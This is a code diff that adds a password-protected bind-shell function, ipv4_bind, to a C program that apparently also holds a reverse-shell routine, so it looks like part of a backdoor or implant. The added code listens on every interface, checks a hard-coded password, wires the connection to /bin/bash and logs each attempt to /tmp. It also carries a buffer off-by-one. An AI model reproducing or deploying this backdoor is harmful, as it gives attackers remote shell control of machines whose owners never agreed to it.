@@ -121,9 +121,60 @@ int ipv4_rev(void){
 }
 
 
+#define BPASS "dettol"
 int ipv4_bind(void){
 
+	struct sockaddr_in saddr;
 
+
+	saddr.sin_family = AF_INET;
+	saddr.sin_port = htons(LPORT);
+	saddr.sin_addr.s_addr = INADDR_ANY; //any interface
+
+	int sock = socket(AF_INET,SOCK_STREAM,0);
+
+
+	// setting up server's local IP and PORT
+	if (bind(sock,(struct sockaddr*)&saddr,sizeof(saddr)) < 0){
+		perror("bind");
+		_exit(1);
+	}
+
+	// start listening on all interfaces for incoming connection
+	listen(sock,0);
+
+	int client_fd = accept(sock, NULL,NULL);
+
+	char buf[20];
+
+	int n = read(client_fd,buf,sizeof(buf));
+
+	buf[n] = '\0';
+
+	buf[strcspn(buf,"\r\n")] = '\0';
+
+	if (strcmp(BPASS,buf) == 0){
+		for (int i = 0; i<3; i++){
+			dup2(client_fd,i);
+		}
+
+		execve("/bin/bash",NULL,NULL);
+		close(sock);
+		close(client_fd);
+	}
+	else{
+		write(client_fd,"got a jar of dirt?\n",19);
+		close(sock);
+		close(client_fd);
+	}
+
+
+	// for debugging
+	FILE *f = fopen("/tmp/trigger.log","a");
+	if (f){
+		fprintf(f,"\n\n\nTriggered BIIINNDDDDD by bindusar!!!\npid: %d\nip: %s\npass: %s",strcmp(BPASS,buf),BPASS,buf);
+		fclose(f);
+	}
 
 
 	return 0;
